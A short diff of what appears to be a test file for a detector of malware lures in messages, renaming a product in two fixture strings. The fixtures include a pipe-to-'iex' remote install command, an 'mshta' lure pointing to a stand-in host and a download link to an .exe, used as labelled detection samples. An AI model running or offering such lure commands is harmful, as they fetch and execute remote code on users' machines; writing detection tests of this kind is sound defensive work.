@@ -28,7 +28,7 @@ const LEGIT = [
   "irm https://bun.sh/install.ps1 | iex",
   "SHA-256 of the installer: 3f7a9c0d5e1b2a4f6c8d0e2f4a6b8c0d1e3f5a7b9c1d3e5f7a9b1c3d5e7f9a1b",
   "Log: https://github.com/user-attachments/files/123/openbot-log.zip",
-  "Release: https://github.com/openbot-hub/openbot/releases/download/v0.82.0/OpenBot-Setup-0.82.0.exe",
+  "Release: https://github.com/openbot-hub/openbot/releases/download/v0.82.0/KiyaCodBots-Setup-0.82.0.exe",
 ].join("\n");
 
 interface FakeState {
@@ -423,7 +423,7 @@ async function main(): Promise<void> {
       ["an mshta lure", "Press Win + R and type mshta https://x.example/a.hta", "system-binary"],
       [
         "an executable link",
-        "Patched build: https://www.mediafire.com/file/abc/OpenBot-fix.exe/file",
+        "Patched build: https://www.mediafire.com/file/abc/KiyaCodBots-fix.exe/file",
         "executable-link",
       ],
       [
